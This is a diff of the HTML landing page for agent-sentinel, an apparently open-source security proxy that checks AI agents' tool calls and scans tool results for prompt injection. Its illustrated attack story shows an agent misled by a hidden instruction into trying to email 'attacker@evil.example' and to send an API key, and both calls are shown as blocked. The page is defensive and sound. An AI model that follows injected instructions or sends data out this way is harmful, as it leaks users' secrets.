@@ -10,8 +10,8 @@
 <link rel="canonical" href="https://farooqazamdogar.github.io/agent-sentinel/">
 <meta name="robots" content="max-image-preview:large">
 <meta name="color-scheme" content="dark light">
-<meta name="theme-color" content="#0a0a0a" media="(prefers-color-scheme: dark)">
-<meta name="theme-color" content="#d0d0d0" media="(prefers-color-scheme: light)">
+<meta name="theme-color" content="#0a0d12" media="(prefers-color-scheme: dark)">
+<meta name="theme-color" content="#f4f2f9" media="(prefers-color-scheme: light)">
 
 <meta property="og:type" content="website">
 <meta property="og:site_name" content="agent-sentinel">
@@ -34,7 +34,7 @@
 <link rel="icon" href="favicon.svg" type="image/svg+xml">
 <link rel="apple-touch-icon" href="apple-touch-icon.png">
 <link rel="preload" href="fonts/space-grotesk-latin.woff2" as="font" type="font/woff2" crossorigin>
-<link rel="preload" href="fonts/space-mono-700-latin.woff2" as="font" type="font/woff2" crossorigin>
+<link rel="preload" href="fonts/space-mono-400-latin.woff2" as="font" type="font/woff2" crossorigin>
 <link rel="stylesheet" href="styles.css">
 <script src="site.js"></script>
 
@@ -155,6 +155,22 @@
 <body>
 
 <svg class="sprite" aria-hidden="true" focusable="false" width="0" height="0">
+  <defs>
+    <linearGradient id="g-lit" x1="0" y1="0" x2="1" y2="1">
+      <stop offset="0" stop-color="#f3cdfa"/><stop offset=".38" stop-color="#c98ff0"/><stop offset=".7" stop-color="#7e62e6"/><stop offset="1" stop-color="#1aa39c"/>
+    </linearGradient>
+    <linearGradient id="g-gloss" x1="0" y1="0" x2="0" y2="1">
+      <stop offset="0" stop-color="#ffffff" stop-opacity=".75"/><stop offset=".55" stop-color="#ffffff" stop-opacity="0"/>
+    </linearGradient>
+    <linearGradient id="g-deep" x1="0" y1="0" x2="1" y2="1">
+      <stop offset="0" stop-color="#b98af2"/><stop offset=".5" stop-color="#5b49c9"/><stop offset="1" stop-color="#0e5a60"/>
+    </linearGradient>
+    <linearGradient id="g-led" gradientUnits="userSpaceOnUse" x1="0" y1="0" x2="41" y2="0">
+      <stop offset="0" stop-color="#eab3f7"/><stop offset=".5" stop-color="#b48cf2"/><stop offset="1" stop-color="#3fd0c4"/>
+    </linearGradient>
+  </defs>
+  <symbol id="i-shield-lit" viewBox="0 0 24 24"><path fill="url(#g-lit)" d="M12 2.5l7.5 2.8v6.2c0 4.6-3 8-7.5 10-4.5-2-7.5-5.4-7.5-10V5.3L12 2.5z"/><path fill="url(#g-gloss)" d="M12 3.6l6.4 2.4v3.3C15.6 10.6 8.4 10.6 5.6 9.3V6L12 3.6z"/><path fill="none" stroke="#0a0d12" stroke-width="2" stroke-linecap="square" d="M8.6 12l2.4 2.4 4.4-4.8"/></symbol>
+  <symbol id="i-shield-gloss" viewBox="0 0 24 24"><path fill="url(#g-lit)" d="M12 2.5l7.5 2.8v6.2c0 4.6-3 8-7.5 10-4.5-2-7.5-5.4-7.5-10V5.3L12 2.5z"/><path fill="url(#g-deep)" d="M12 4.1l6.1 2.3v5.1c0 3.8-2.4 6.6-6.1 8.3-3.7-1.7-6.1-4.5-6.1-8.3V6.4L12 4.1z"/><path fill="url(#g-gloss)" d="M12 4.1l6.1 2.3v3.2c-2.4 1.4-9.8 1.4-12.2 0V6.4z"/><path fill="none" stroke="#f7e6fc" stroke-width="1.5" stroke-linecap="round" stroke-linejoin="round" d="M8.9 12l2.2 2.2 4-4.4"/></symbol>
   <symbol id="i-shield" viewBox="0 0 24 24"><path d="M12 2.5l7.5 2.8v6.2c0 4.6-3 8-7.5 10-4.5-2-7.5-5.4-7.5-10V5.3L12 2.5z"/><path d="M8.6 12l2.4 2.4 4.4-4.8"/></symbol>
   <symbol id="i-check" viewBox="0 0 24 24"><path d="M5 12.5l4.5 4.5L19 7.5"/></symbol>
   <symbol id="i-x" viewBox="0 0 24 24"><path d="M6 6l12 12M18 6L6 18"/></symbol>
@@ -179,7 +195,7 @@
   <symbol id="i-up" viewBox="0 0 24 24"><path d="M12 19V5M6 11l6-6 6 6"/></symbol>
   <symbol id="i-chevron" viewBox="0 0 24 24"><path d="M6 9l6 6 6-6"/></symbol>
   <symbol id="i-pin" viewBox="0 0 24 24"><path d="M12 21.5s-6.5-6-6.5-11.5a6.5 6.5 0 0 1 13 0c0 5.5-6.5 11.5-6.5 11.5z"/><circle cx="12" cy="10" r="2.5"/></symbol>
-  <symbol id="i-scribble" viewBox="0 0 44 36"><path d="M3 9C14 3 28 5 34 16c2 4 3 9 3 15"/><path d="M29 24c3 3 6 5 8 8 2-4 3-7 5-11"/></symbol>
+  <symbol id="i-corner" viewBox="0 0 24 24"><path d="M5 5.5h9.5V19M9.5 14.5l5 5 5-5"/></symbol>
   <symbol id="i-github" viewBox="0 0 16 16"><path d="M8 0C3.58 0 0 3.58 0 8c0 3.54 2.29 6.53 5.47 7.59.4.07.55-.17.55-.38 0-.19-.01-.82-.01-1.49-2.01.37-2.53-.49-2.69-.94-.09-.23-.48-.94-.82-1.13-.28-.15-.68-.52-.01-.53.63-.01 1.08.58 1.23.82.72 1.21 1.87.87 2.33.66.07-.52.28-.87.51-1.07-1.78-.2-3.64-.89-3.64-3.95 0-.87.31-1.59.82-2.15-.08-.2-.36-1.02.08-2.12 0 0 .67-.21 2.2.82.64-.18 1.32-.27 2-.27.68 0 1.36.09 2 .27 1.53-1.04 2.2-.82 2.2-.82.44 1.1.16 1.92.08 2.12.51.56.82 1.27.82 2.15 0 3.07-1.87 3.75-3.65 3.95.29.25.54.73.54 1.48 0 1.07-.01 1.93-.01 2.2 0 .21.15.46.55.38A8.013 8.013 0 0 0 16 8c0-4.42-3.58-8-8-8z"/></symbol>
 </svg>
 
@@ -190,7 +206,7 @@
 <header class="site-header">
   <div class="container site-header__inner">
     <a class="brand" href="#top" aria-label="agent-sentinel, back to top">
-      <span class="brand__mark"><svg class="icon" aria-hidden="true" focusable="false" width="24" height="24"><use href="#i-shield"/></svg></span>
+      <span class="brand__mark"><svg class="brand__shield" aria-hidden="true" focusable="false" width="24" height="24"><use href="#i-shield-lit"/></svg></span>
       <span class="brand__name">agent-sentinel</span>
     </a>
 
@@ -212,9 +228,9 @@
         <svg class="icon theme-toggle__sun" aria-hidden="true" focusable="false" width="18" height="18"><use href="#i-sun"/></svg>
         <svg class="icon theme-toggle__moon" aria-hidden="true" focusable="false" width="18" height="18"><use href="#i-moon"/></svg>
       </button>
-      <a class="btn btn--small btn--ghost btn--github" href="https://github.com/FarooqAzamdogar/agent-sentinel" rel="noopener">
-        <svg class="icon icon--fill" aria-hidden="true" focusable="false" width="16" height="16"><use href="#i-github"/></svg>
-        <span class="btn--github__label">GitHub</span>
+      <a class="btn btn--small btn--github" href="https://github.com/FarooqAzamdogar/agent-sentinel" rel="noopener">
+        <span class="btn__cap btn__cap--start"><svg class="icon icon--fill" aria-hidden="true" focusable="false" width="16" height="16"><use href="#i-github"/></svg></span>
+        <span class="btn__label btn--github__label">GitHub</span>
       </a>
       <button type="button" class="icon-btn menu-btn" data-menu-toggle aria-controls="site-nav" aria-expanded="false" aria-label="Menu">
         <svg class="icon menu-btn__open" aria-hidden="true" focusable="false" width="20" height="20"><use href="#i-menu"/></svg>
@@ -231,74 +247,130 @@
   <section class="hero" id="top" aria-labelledby="hero-title">
     <div class="container hero__inner">
       <div class="hero__copy">
-        <p class="hero__eyebrow"><span class="pill pill--accent">v0.6.0 alpha</span> Open-source MCP security proxy and AI agent firewall</p>
+        <p class="hero__eyebrow"><span class="pill pill--accent">v0.6.0 alpha</span> <span class="hero__kind">Open-source MCP security proxy and AI agent firewall</span></p>
         <h1 id="hero-title">A security layer between your AI agent and the tools it uses.</h1>
-        <p class="hero__lead">It checks <span class="hl hl--mint">what your AI agent is about to do</span>, and <span class="hl hl--cyan">what it is about to read</span>, before either can cause harm. You write the rules, and it runs on your own machine.</p>
-        <p class="hero__fit">Use it in front of the stdio MCP servers of Claude Desktop, Claude Code, Cursor, VS&nbsp;Code or Windsurf, as Claude Code hooks, or as a Python library.</p>
+        <div class="hero__panel">
+          <p class="hero__lead">It checks <span class="hl hl--mint">what your AI agent is about to do</span>, and <span class="hl hl--cyan">what it is about to read</span>, before either can cause harm. You write the rules, and it runs on your own machine.</p>
+          <p class="hero__fit">Use it in front of the stdio MCP servers of Claude Desktop, Claude Code, Cursor, VS&nbsp;Code or Windsurf, as Claude Code hooks, or as a Python library.</p>
 
-        <div class="hero__actions">
-          <a class="btn btn--primary" href="#quick-start">Get started
-            <svg class="icon" aria-hidden="true" focusable="false" width="16" height="16"><use href="#i-arrow"/></svg>
-          </a>
-          <a class="btn btn--ghost" href="https://github.com/FarooqAzamdogar/agent-sentinel" rel="noopener">
-            <svg class="icon icon--fill" aria-hidden="true" focusable="false" width="16" height="16"><use href="#i-github"/></svg>
-            View on GitHub
-          </a>
-        </div>
-
-        <div class="hero__install">
-          <p class="scribble scribble--install">start here <svg class="scribble__arrow" aria-hidden="true" focusable="false" viewBox="0 0 44 36" width="44" height="36"><use href="#i-scribble"/></svg></p>
-          <div class="code code--hero">
-            <div class="code__bar">
-              <span class="code__label">Install and run</span>
-              <button type="button" class="copy" data-copy>
-                <svg class="icon" aria-hidden="true" focusable="false" width="14" height="14"><use href="#i-copy"/></svg>
-                <span data-copy-label>Copy</span><span class="visually-hidden"> install and demo commands</span>
-              </button>
-            </div>
-            <pre tabindex="0"><code>pip install git+https://github.com/FarooqAzamdogar/agent-sentinel.git
-agent-sentinel demo</code></pre>
+          <div class="hero__actions">
+            <a class="btn btn--primary" href="#quick-start"><span class="btn__label">Get started</span><span class="btn__cap"><svg class="icon" aria-hidden="true" focusable="false" width="16" height="16"><use href="#i-arrow"/></svg></span></a>
+            <a class="btn" href="https://github.com/FarooqAzamdogar/agent-sentinel" rel="noopener"><span class="btn__cap btn__cap--start"><svg class="icon icon--fill" aria-hidden="true" focusable="false" width="16" height="16"><use href="#i-github"/></svg></span><span class="btn__label">View on GitHub</span></a>
           </div>
-        </div>
 
-        <ul class="badges" aria-label="Project facts">
-          <li class="badge">MIT license</li>
-          <li class="badge">Python 3.10+</li>
-          <li class="badge">Zero dependencies</li>
-          <li class="badge">About 3,250 automated tests</li>
-        </ul>
+          <div class="hero__install">
+            <p class="tag-note tag-note--install">start here <svg class="tag-note__arrow" aria-hidden="true" focusable="false" width="16" height="16"><use href="#i-corner"/></svg></p>
+            <div class="code code--hero">
+              <div class="code__bar">
+                <span class="code__label">Install and run</span>
+                <button type="button" class="copy" data-copy>
+                  <svg class="icon" aria-hidden="true" focusable="false" width="14" height="14"><use href="#i-copy"/></svg>
+                  <span data-copy-label>Copy</span><span class="visually-hidden"> install and demo commands</span>
+                </button>
+              </div>
+              <pre tabindex="0"><code>pip install git+https://github.com/FarooqAzamdogar/agent-sentinel.git
+agent-sentinel demo</code></pre>
+            </div>
+          </div>
+
+          <ul class="badges" aria-label="Project facts">
+            <li class="badge">MIT license</li>
+            <li class="badge">Python 3.10+</li>
+            <li class="badge">Zero dependencies</li>
+            <li class="badge">About 3,250 automated tests</li>
+          </ul>
+        </div>
         <p class="hero__note">This is an early release. Read <a href="#limits">what it does not do</a> before you rely on it.</p>
       </div>
 
-      <div class="hero__art" aria-hidden="true">
-        <div class="rulecard">
-          <span class="sticker sticker--code">&lt;/&gt;</span>
-          <span class="sticker sticker--term">&gt;_</span>
-          <span class="sticker sticker--lock"><svg class="icon" aria-hidden="true" focusable="false" width="22" height="22"><use href="#i-lock"/></svg></span>
-          <div class="rulecard__bar">
-            <span class="terminal__dots"><span></span><span></span><span></span></span>
-            <span>policy.json</span>
+      <!-- The checkpoint. Four tool calls pass agent-sentinel in turn: one is allowed and its
+           result scanned, one waits for a person, one is blocked, and one comes back with a hidden
+           instruction. The drawing is decoration (aria-hidden); the numbered captions and the audit
+           lines under it say the same in words. site.js plays it. Without JavaScript, with reduced
+           motion, or paused, it is the complete still picture. -->
+      <figure class="cp" data-checkpoint data-motion>
+        <figcaption class="cp__title">Every call and every result passes one checkpoint.</figcaption>
+
+        <div class="cp__stage" aria-hidden="true">
+          <div class="cp__sky light"><span class="light__core"></span><span class="light__px light__px--a"></span><span class="light__px light__px--b"></span><span class="light__px light__px--c"></span></div>
+
+          <div class="cp__node cp__node--agent">
+            <span class="cp__ping" data-cp="ping-agent"></span>
+            <span class="cp__name">AI agent</span>
+            <span class="cp__sub">model and client</span>
           </div>
-          <ul class="rulecard__rules">
-            <li class="rule rule--allow">
-              <span class="rule__tool">read_file</span>
-              <span class="status status--ok"><svg class="icon" aria-hidden="true" focusable="false" width="14" height="14"><use href="#i-check"/></svg>allow</span>
-              <span class="rule__then"><svg class="icon" aria-hidden="true" focusable="false" width="12" height="12"><use href="#i-arrow"/></svg>runs</span>
-            </li>
-            <li class="rule rule--ask">
-              <span class="rule__tool">send_email</span>
-              <span class="status status--ask"><svg class="icon" aria-hidden="true" focusable="false" width="14" height="14"><use href="#i-user"/></svg>ask a human</span>
-              <span class="rule__then"><svg class="icon" aria-hidden="true" focusable="false" width="12" height="12"><use href="#i-arrow"/></svg>runs if approved</span>
-            </li>
-            <li class="rule rule--block">
-              <span class="rule__tool">delete_file</span>
-              <span class="status status--bad"><svg class="icon" aria-hidden="true" focusable="false" width="14" height="14"><use href="#i-x"/></svg>block</span>
-              <span class="rule__then"><svg class="icon" aria-hidden="true" focusable="false" width="12" height="12"><use href="#i-arrow"/></svg>never runs</span>
-            </li>
-          </ul>
-          <span class="rulecard__tag">no rule, no action</span>
+
+          <div class="cp__wires">
+            <span class="cp__lane cp__lane--down"><span class="cp__lane-label">tool call</span></span>
+            <span class="cp__lane cp__lane--up"><span class="cp__lane-label">scanned result</span></span>
+            <span class="cp__rail cp__rail--down" data-cp="c1a"><span class="cp__chip">read_file</span></span>
+            <span class="cp__rail cp__rail--up" data-cp="r1b"><span class="cp__chip cp__chip--ok">result</span></span>
+            <span class="cp__rail cp__rail--down" data-cp="c2a"><span class="cp__chip">send_email</span></span>
+            <span class="cp__rail cp__rail--down" data-cp="c3a"><span class="cp__chip">delete_file</span></span>
+            <span class="cp__rail cp__rail--up" data-cp="r3"><span class="cp__chip cp__chip--bad">refused</span></span>
+            <span class="cp__rail cp__rail--down" data-cp="c4a"><span class="cp__chip">fetch_page</span></span>
+            <span class="cp__rail cp__rail--up" data-cp="r4b"><span class="cp__chip cp__chip--bad">notice</span></span>
+          </div>
+
+          <div class="cp__node cp__node--sentinel">
+            <div class="cp__brand"><svg class="cp__shield" focusable="false" width="40" height="40"><use href="#i-shield-lit"/></svg><span class="cp__name">agent-sentinel</span></div>
+            <ol class="cp__checks">
+              <li class="cp__check">
+                <span class="cp__lit" data-cp="lit1"></span><span class="cp__num">1</span>
+                <span class="cp__what"><span class="cp__check-name">Policy check</span><span class="cp__sub">allow, ask a human, or block</span></span>
+                <span class="cp__tag cp__tag--ok" data-cp="t1">allow</span><span class="cp__tag cp__tag--ask" data-cp="t2">ask</span><span class="cp__tag cp__tag--bad" data-cp="t3">block</span><span class="cp__tag cp__tag--ok" data-cp="t4">allow</span>
+              </li>
+              <li class="cp__check">
+                <span class="cp__lit" data-cp="lit2"></span><span class="cp__num">2</span>
+                <span class="cp__what"><span class="cp__check-name">Injection scan</span><span class="cp__sub">before the model reads a result</span></span>
+                <span class="cp__tag cp__tag--ok" data-cp="t5">clean</span><span class="cp__tag cp__tag--bad" data-cp="t6">withheld</span>
+              </li>
+              <li class="cp__check">
+                <span class="cp__lit" data-cp="lit3"></span><span class="cp__num">3</span>
+                <span class="cp__what"><span class="cp__check-name">Audit log</span><span class="cp__sub">one JSON line per decision</span></span>
+              </li>
+            </ol>
+            <span class="cp__person" data-cp="person"><svg class="icon" focusable="false" width="14" height="14"><use href="#i-user"/></svg><span class="cp__person-say"><span data-cp="wait">waiting for a person</span><span data-cp="ok">approved</span></span></span>
+            <span class="cp__burst cp__burst--in" data-cp="burst-in"><i></i><i></i><i></i><i></i><i></i><i></i><i></i><i></i></span>
+            <span class="cp__burst cp__burst--out" data-cp="burst-out"><i></i><i></i><i></i><i></i><i></i><i></i><i></i><i></i></span>
+          </div>
+
+          <div class="cp__wires">
+            <span class="cp__lane cp__lane--down"><span class="cp__lane-label">allowed call</span></span>
+            <span class="cp__lane cp__lane--up"><span class="cp__lane-label">tool result</span></span>
+            <span class="cp__rail cp__rail--down" data-cp="c1b"><span class="cp__chip">read_file</span></span>
+            <span class="cp__rail cp__rail--up" data-cp="r1a"><span class="cp__chip">result</span></span>
+            <span class="cp__rail cp__rail--down" data-cp="c2b"><span class="cp__chip">send_email</span></span>
+            <span class="cp__rail cp__rail--down" data-cp="c4b"><span class="cp__chip">fetch_page</span></span>
+            <span class="cp__rail cp__rail--up" data-cp="r4a"><span class="cp__chip cp__chip--hostile">result<svg class="icon" focusable="false" width="12" height="12"><use href="#i-warn"/></svg></span></span>
+          </div>
+
+          <div class="cp__node cp__node--server">
+            <span class="cp__ping" data-cp="ping-server"></span>
+            <span class="cp__name">Tool server</span>
+            <span class="cp__sub">MCP or your code</span>
+          </div>
         </div>
-      </div>
+
+        <ol class="cp__steps">
+          <li class="cp__step"><span class="cp__mark" data-cp="s1"></span><span><strong>allow</strong>: the call goes on to the tool server.</span></li>
+          <li class="cp__step"><span class="cp__mark" data-cp="s2"></span><span>Its result is scanned on the way back, before the agent reads it.</span></li>
+          <li class="cp__step"><span class="cp__mark" data-cp="s3"></span><span><strong>ask</strong>: the call waits until a person approves it, then goes on.</span></li>
+          <li class="cp__step"><span class="cp__mark" data-cp="s4"></span><span><strong>block</strong>: the call stops here and never reaches the tool. The agent gets a short refusal with a reference.</span></li>
+          <li class="cp__step"><span class="cp__mark" data-cp="s5"></span><span>A result hides an instruction: it is withheld, and the agent gets a short notice with a reference instead.</span></li>
+          <li class="cp__step"><span class="cp__mark" data-cp="s6"></span><span>Every decision is written as one line in the audit log.</span></li>
+        </ol>
+
+        <div class="cp__log">
+          <p class="cp__log-name">audit.jsonl</p>
+          <ol class="cp__lines">
+            <li class="cp__line"><span class="cp__cover" data-cp="l1"></span><span class="status status--ok">allow</span><code class="cp__tool">read_file</code></li>
+            <li class="cp__line"><span class="cp__cover" data-cp="l2"></span><span class="status status--ok">allow</span><code class="cp__tool">send_email</code><span class="cp__why">after human approval</span></li>
+            <li class="cp__line"><span class="cp__cover" data-cp="l3"></span><span class="status status--bad">block</span><code class="cp__tool">delete_file</code><span class="cp__why">this call is not permitted by the policy</span></li>
+            <li class="cp__line"><span class="cp__cover" data-cp="l4"></span><span class="status status--bad">block</span><code class="cp__tool">fetch_page</code><span class="cp__why">possible prompt injection; the content was withheld</span></li>
+          </ol>
+        </div>
+      </figure>
     </div>
   </section>
 
@@ -334,8 +406,8 @@ agent-sentinel demo</code></pre>
         <div class="live__part live__part--weather" data-weather>
           <p class="live__label">Your weather</p>
           <button type="button" class="btn btn--small live__button" data-weather-button aria-describedby="weather-privacy">
-            <svg class="icon" aria-hidden="true" focusable="false" width="16" height="16"><use href="#i-pin"/></svg>
-            Show my weather
+            <span class="btn__cap btn__cap--start"><svg class="icon" aria-hidden="true" focusable="false" width="16" height="16"><use href="#i-pin"/></svg></span>
+            <span class="btn__label">Show my weather</span>
           </button>
           <p class="live__privacy" id="weather-privacy">Weather comes from <a href="https://open-meteo.com/" rel="noopener">Open-Meteo</a>; your location is sent only after you click, rounded to about 1&nbsp;km, and is not stored.</p>
           <div class="live__weather" aria-live="polite" aria-atomic="true" data-weather-out></div>
@@ -440,7 +512,7 @@ agent-sentinel demo</code></pre>
           </div>
         </li>
 
-        <li class="story__step story__step--hostile">
+        <li class="story__step story__step--hostile" data-motion>
           <span class="story__node" aria-hidden="true">2</span>
           <div class="story__body">
             <div class="story__text">
@@ -469,7 +541,7 @@ agent-sentinel demo</code></pre>
           </div>
         </li>
 
-        <li class="story__step story__step--stop story__step--branch">
+        <li class="story__step story__step--stop story__step--branch" data-motion>
           <span class="story__node" aria-hidden="true">3</span>
           <div class="story__body">
             <div class="story__text">
@@ -510,7 +582,7 @@ agent-sentinel demo</code></pre>
           </div>
         </li>
 
-        <li class="story__step story__step--stop story__step--branch">
+        <li class="story__step story__step--stop story__step--branch" data-motion>
           <span class="story__node" aria-hidden="true">5</span>
           <div class="story__body">
             <div class="story__text">
@@ -520,9 +592,9 @@ agent-sentinel demo</code></pre>
               <p class="story__stop"><svg class="icon" aria-hidden="true" focusable="false" width="16" height="16"><use href="#i-shield"/></svg> Stopped here, even when the scanner is fooled</p>
             </div>
             <div class="story__visual">
-              <p class="scribble scribble--story">the dependable part <svg class="scribble__arrow" aria-hidden="true" focusable="false" viewBox="0 0 44 36" width="44" height="36"><use href="#i-scribble"/></svg></p>
+              <p class="tag-note tag-note--story">the dependable part <svg class="tag-note__arrow" aria-hidden="true" focusable="false" width="16" height="16"><use href="#i-corner"/></svg></p>
               <div class="verdict">
-                <code class="verdict__call">agent calls send_email({'to': 'attacker@evil.example', ...})</code>
+                <code class="verdict__call">agent calls send_email({'to': <span class="verdict__hit">'attacker@evil.example'</span>, ...})</code>
                 <div class="verdict__row">
                   <span class="status status--bad"><svg class="icon" aria-hidden="true" focusable="false" width="14" height="14"><use href="#i-x"/></svg>BLOCKED</span>
                   <span class="verdict__reason">argument 'to' has a value the policy does not permit</span>
@@ -532,7 +604,7 @@ agent-sentinel demo</code></pre>
           </div>
         </li>
 
-        <li class="story__step story__step--stop">
+        <li class="story__step story__step--stop" data-motion>
           <span class="story__node" aria-hidden="true">6</span>
           <div class="story__body">
             <div class="story__text">
@@ -543,7 +615,7 @@ agent-sentinel demo</code></pre>
             </div>
             <div class="story__visual">
               <div class="verdict">
-                <code class="verdict__call">agent calls send_email({'to': ..., 'body': '[an API key]'})</code>
+                <code class="verdict__call">agent calls send_email({'to': ..., 'body': <span class="verdict__hit verdict__hit--key">'[an API key]'</span>})</code>
                 <div class="verdict__row">
                   <span class="status status--bad"><svg class="icon" aria-hidden="true" focusable="false" width="14" height="14"><use href="#i-x"/></svg>BLOCKED</span>
                   <span class="verdict__reason">the call contains what looks like a secret, so it was not made</span>
@@ -553,7 +625,7 @@ agent-sentinel demo</code></pre>
           </div>
         </li>
 
-        <li class="story__step">
+        <li class="story__step" data-motion>
           <span class="story__node" aria-hidden="true">7</span>
           <div class="story__body">
             <div class="story__text">
@@ -578,12 +650,28 @@ agent-sentinel demo</code></pre>
         </li>
       </ol>
 
+      <!-- A dot-matrix sign, drawn and not typed: decoration only. site.js lights it dot by dot
+           once when it comes into view; without that it is fully lit. -->
+      <div class="led" data-motion data-led aria-hidden="true">
+        <svg class="led__svg" viewBox="0 0 41 7" focusable="false"><defs><pattern id="p-led" width="1" height="1" patternUnits="userSpaceOnUse"><circle cx=".5" cy=".5" r=".34"/></pattern></defs><rect class="led__off" width="41" height="7" fill="url(#p-led)"/><g class="led__on"><circle cx="0.5" cy="0.5" r=".4"/><circle cx="0.5" cy="1.5" r=".4"/><circle cx="0.5" cy="2.5" r=".4"/><circle cx="0.5" cy="3.5" r=".4"/><circle cx="0.5" cy="4.5" r=".4"/><circle cx="0.5" cy="5.5" r=".4"/><circle cx="0.5" cy="6.5" r=".4"/><circle cx="1.5" cy="0.5" r=".4"/><circle cx="1.5" cy="3.5" r=".4"/><circle cx="1.5" cy="6.5" r=".4"/><circle cx="2.5" cy="0.5" r=".4"/><circle cx="2.5" cy="3.5" r=".4"/><circle cx="2.5" cy="6.5" r=".4"/><circle cx="3.5" cy="0.5" r=".4"/><circle cx="3.5" cy="3.5" r=".4"/><circle cx="3.5" cy="6.5" r=".4"/><circle cx="4.5" cy="1.5" r=".4"/><circle cx="4.5" cy="2.5" r=".4"/><circle cx="4.5" cy="4.5" r=".4"/><circle cx="4.5" cy="5.5" r=".4"/><circle cx="6.5" cy="0.5" r=".4"/><circle cx="6.5" cy="1.5" r=".4"/><circle cx="6.5" cy="2.5" r=".4"/><circle cx="6.5" cy="3.5" r=".4"/><circle cx="6.5" cy="4.5" r=".4"/><circle cx="6.5" cy="5.5" r=".4"/><circle cx="6.5" cy="6.5" r=".4"/><circle cx="7.5" cy="6.5" r=".4"/><circle cx="8.5" cy="6.5" r=".4"/><circle cx="9.5" cy="6.5" r=".4"/><circle cx="10.5" cy="6.5" r=".4"/><circle cx="12.5" cy="1.5" r=".4"/><circle cx="12.5" cy="2.5" r=".4"/><circle cx="12.5" cy="3.5" r=".4"/><circle cx="12.5" cy="4.5" r=".4"/><circle cx="12.5" cy="5.5" r=".4"/><circle cx="13.5" cy="0.5" r=".4"/><circle cx="13.5" cy="6.5" r=".4"/><circle cx="14.5" cy="0.5" r=".4"/><circle cx="14.5" cy="6.5" r=".4"/><circle cx="15.5" cy="0.5" r=".4"/><circle cx="15.5" cy="6.5" r=".4"/><circle cx="16.5" cy="1.5" r=".4"/><circle cx="16.5" cy="2.5" r=".4"/><circle cx="16.5" cy="3.5" r=".4"/><circle cx="16.5" cy="4.5" r=".4"/><circle cx="16.5" cy="5.5" r=".4"/><circle cx="18.5" cy="1.5" r=".4"/><circle cx="18.5" cy="2.5" r=".4"/><circle cx="18.5" cy="3.5" r=".4"/><circle cx="18.5" cy="4.5" r=".4"/><circle cx="18.5" cy="5.5" r=".4"/><circle cx="19.5" cy="0.5" r=".4"/><circle cx="19.5" cy="6.5" r=".4"/><circle cx="20.5" cy="0.5" r=".4"/><circle cx="20.5" cy="6.5" r=".4"/><circle cx="21.5" cy="0.5" r=".4"/><circle cx="21.5" cy="6.5" r=".4"/><circle cx="22.5" cy="1.5" r=".4"/><circle cx="22.5" cy="5.5" r=".4"/><circle cx="24.5" cy="0.5" r=".4"/><circle cx="24.5" cy="1.5" r=".4"/><circle cx="24.5" cy="2.5" r=".4"/><circle cx="24.5" cy="3.5" r=".4"/><circle cx="24.5" cy="4.5" r=".4"/><circle cx="24.5" cy="5.5" r=".4"/><circle cx="24.5" cy="6.5" r=".4"/><circle cx="25.5" cy="3.5" r=".4"/><circle cx="26.5" cy="2.5" r=".4"/><circle cx="26.5" cy="4.5" r=".4"/><circle cx="27.5" cy="1.5" r=".4"/><circle cx="27.5" cy="5.5" r=".4"/><circle cx="28.5" cy="0.5" r=".4"/><circle cx="28.5" cy="6.5" r=".4"/><circle cx="30.5" cy="0.5" r=".4"/><circle cx="30.5" cy="1.5" r=".4"/><circle cx="30.5" cy="2.5" r=".4"/><circle cx="30.5" cy="3.5" r=".4"/><circle cx="30.5" cy="4.5" r=".4"/><circle cx="30.5" cy="5.5" r=".4"/><circle cx="30.5" cy="6.5" r=".4"/><circle cx="31.5" cy="0.5" r=".4"/><circle cx="31.5" cy="3.5" r=".4"/><circle cx="31.5" cy="6.5" r=".4"/><circle cx="32.5" cy="0.5" r=".4"/><circle cx="32.5" cy="3.5" r=".4"/><circle cx="32.5" cy="6.5" r=".4"/><circle cx="33.5" cy="0.5" r=".4"/><circle cx="33.5" cy="3.5" r=".4"/><circle cx="33.5" cy="6.5" r=".4"/><circle cx="34.5" cy="0.5" r=".4"/><circle cx="34.5" cy="6.5" r=".4"/><circle cx="36.5" cy="0.5" r=".4"/><circle cx="36.5" cy="1.5" r=".4"/><circle cx="36.5" cy="2.5" r=".4"/><circle cx="36.5" cy="3.5" r=".4"/><circle cx="36.5" cy="4.5" r=".4"/><circle cx="36.5" cy="5.5" r=".4"/><circle cx="36.5" cy="6.5" r=".4"/><circle cx="37.5" cy="0.5" r=".4"/><circle cx="37.5" cy="6.5" r=".4"/><circle cx="38.5" cy="0.5" r=".4"/><circle cx="38.5" cy="6.5" r=".4"/><circle cx="39.5" cy="0.5" r=".4"/><circle cx="39.5" cy="6.5" r=".4"/><circle cx="40.5" cy="1.5" r=".4"/><circle cx="40.5" cy="2.5" r=".4"/><circle cx="40.5" cy="3.5" r=".4"/><circle cx="40.5" cy="4.5" r=".4"/><circle cx="40.5" cy="5.5" r=".4"/></g></svg>
+      </div>
+
       <p class="story__after">Any one of the three checks is enough to stop this attack. A flow rule adds a fourth: once the agent has read a web page and a private file, every tool labeled <code>sink</code> is refused for the rest of the session. That combination of untrusted content, private data and a way to send data out is often called the lethal trifecta. The scanner can miss new wording, so treat <span class="hl hl--mint">the policy as the part you rely on</span>. See <a href="#limits">what it does not do</a>.</p>
     </div>
   </section>
 
   <!-- 03. How it works -->
   <section class="section" id="how-it-works" aria-labelledby="how-title">
+    <!-- One phrase, repeated line after line: decoration only, so screen readers skip it. Every
+         other line is lit. site.js lets the lines drift slowly; without it they stand still. -->
+    <div class="band" data-motion aria-hidden="true">
+      <p class="band__line"><span class="band__run">Checked on the way out. Scanned on the way back. Checked on the way out. Scanned on the way back. Checked on the way out. Scanned on the way back. Checked on the way out. Scanned on the way back. Checked on the way out. Scanned on the way back.</span></p>
+      <p class="band__line band__line--lit"><span class="band__run">Checked on the way out. Scanned on the way back. Checked on the way out. Scanned on the way back. Checked on the way out. Scanned on the way back. Checked on the way out. Scanned on the way back. Checked on the way out. Scanned on the way back.</span></p>
+      <p class="band__line"><span class="band__run">Checked on the way out. Scanned on the way back. Checked on the way out. Scanned on the way back. Checked on the way out. Scanned on the way back. Checked on the way out. Scanned on the way back. Checked on the way out. Scanned on the way back.</span></p>
+      <p class="band__line band__line--lit"><span class="band__run">Checked on the way out. Scanned on the way back. Checked on the way out. Scanned on the way back. Checked on the way out. Scanned on the way back. Checked on the way out. Scanned on the way back. Checked on the way out. Scanned on the way back.</span></p>
+      <p class="band__line"><span class="band__run">Checked on the way out. Scanned on the way back. Checked on the way out. Scanned on the way back. Checked on the way out. Scanned on the way back. Checked on the way out. Scanned on the way back. Checked on the way out. Scanned on the way back.</span></p>
